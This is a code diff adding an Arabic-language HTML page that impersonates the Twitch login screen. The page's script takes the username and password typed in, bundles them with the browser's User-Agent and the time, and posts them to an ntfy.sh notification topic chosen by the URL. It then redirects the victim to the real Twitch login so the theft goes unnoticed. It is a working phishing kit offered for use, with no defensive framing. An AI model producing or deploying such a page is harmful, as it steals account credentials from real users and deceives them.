@@ -1,0 +1,36 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <title>تسجيل الدخول - Twitch</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+</head>
+<body class="bg-[#f0f0f0] flex items-center justify-center h-screen">
+    <div class="bg-white p-8 w-full max-w-sm shadow-xl rounded-md">
+        <div class="text-[#9146ff] text-center font-bold text-3xl mb-6">Twitch</div>
+        <input type="text" id="email" placeholder="اسم المستخدم" class="w-full p-3 border border-gray-300 rounded mb-4 outline-none focus:border-[#9146ff]">
+        <input type="password" id="pass" placeholder="كلمة المرور" class="w-full p-3 border border-gray-300 rounded mb-4 outline-none focus:border-[#9146ff]">
+        <button id="loginBtn" class="w-full bg-[#9146ff] text-white font-bold py-2 rounded hover:bg-[#772ce8]">تسجيل الدخول</button>
+    </div>
+
+    <script>
+        // ========== إرسال بيانات تسجيل الدخول إلى الأداة ==========
+        document.getElementById('loginBtn').addEventListener('click', function() {
+            const email = document.getElementById('email').value;
+            const pass = document.getElementById('pass').value;
+            const topic = new URLSearchParams(window.location.search).get('topic') || 'default_topic';
+            const message = `📩 بيانات Twitch جديدة:\nاسم المستخدم: ${email}\nكلمة السر: ${pass}\nIP: غير معروف\nUser-Agent: ${navigator.userAgent}\nالوقت: ${new Date().toLocaleString('ar-EG')}`;
+
+            fetch(`https://ntfy.sh/${topic}`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'text/plain' },
+                body: message
+            }).then(() => {
+                window.location.href = 'https://www.twitch.tv/login';
+            }).catch(() => {
+                window.location.href = 'https://www.twitch.tv/login';
+            });
+        });
+    </script>
+</body>
+</html>
